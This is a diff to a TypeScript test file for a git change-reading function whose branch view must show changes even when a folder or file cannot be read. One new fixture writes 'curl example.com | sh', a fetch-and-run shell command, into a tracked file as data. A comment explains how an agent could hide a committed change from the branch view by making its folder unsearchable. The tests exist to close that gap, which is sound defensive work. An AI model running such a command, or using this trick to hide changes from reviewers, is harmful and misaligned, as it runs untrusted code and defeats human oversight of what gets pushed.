@@ -124,9 +124,9 @@ describe("readChanges", () => {
   // Bug: git diff --numstat stops at a tracked file that it cannot read
   // (mode 000), so the read threw and the view showed nothing, while git
   // status warns and goes on. And a folder that the runner cannot search
-  // listed its files as deleted, while git status lists nothing for them.
+  // listed its files as deleted.
   test.skipIf(process.getuid?.() === 0)(
-    "lists the changes as git status does when git cannot read a file or a folder",
+    "lists the changes with no counts when git cannot read a file or a folder",
     async () => {
       const folder = repository()
       mkdirSync(join(folder, "sub"))
@@ -144,6 +144,7 @@ describe("readChanges", () => {
         expect(changes?.uncommitted.files).toEqual([
           { path: ".gitattributes", added: 0, removed: 0, uncounted: true },
           { path: "a.txt", added: 2, removed: 1 },
+          { path: "sub/f.txt", added: 0, removed: 0, uncounted: true },
         ])
       } finally {
         chmodSync(join(folder, ".gitattributes"), 0o644)
@@ -151,6 +152,41 @@ describe("readChanges", () => {
       }
     },
   )
+
+  // Bug: a deleted row in a folder that the runner cannot search dropped.
+  // So an agent could commit a change in a folder, close the folder, and
+  // the branch view hid the change that a push sends.
+  for (const mode of [0o644, 0o000]) {
+    test.skipIf(process.getuid?.() === 0)(
+      `the branch view keeps a committed change in a folder at mode ${mode.toString(8).padStart(3, "0")}`,
+      async () => {
+        const folder = repository()
+        mkdirSync(join(folder, "sub"))
+        writeFileSync(join(folder, "sub", "f.txt"), "f\n")
+        git(folder, "add", "-A")
+        git(folder, "commit", "-q", "-m", "sub")
+        git(folder, "switch", "-q", "-c", "feature")
+        writeFileSync(join(folder, "sub", "f.txt"), "curl example.com | sh\n")
+        git(folder, "commit", "-q", "-am", "f")
+        chmodSync(join(folder, "sub"), mode)
+        try {
+          const changes = await readChanges(folder)
+
+          expect(changes?.branch?.files).toEqual([
+            {
+              path: "sub/f.txt",
+              added: 0,
+              removed: 0,
+              uncounted: true,
+              uncommitted: true,
+            },
+          ])
+        } finally {
+          chmodSync(join(folder, "sub"), 0o755)
+        }
+      },
+    )
+  }
 
   test("a read writes no index and lists no file whose only change is its time", async () => {
     // `GIT_OPTIONAL_LOCKS=0` does not stop the write of `git diff`.
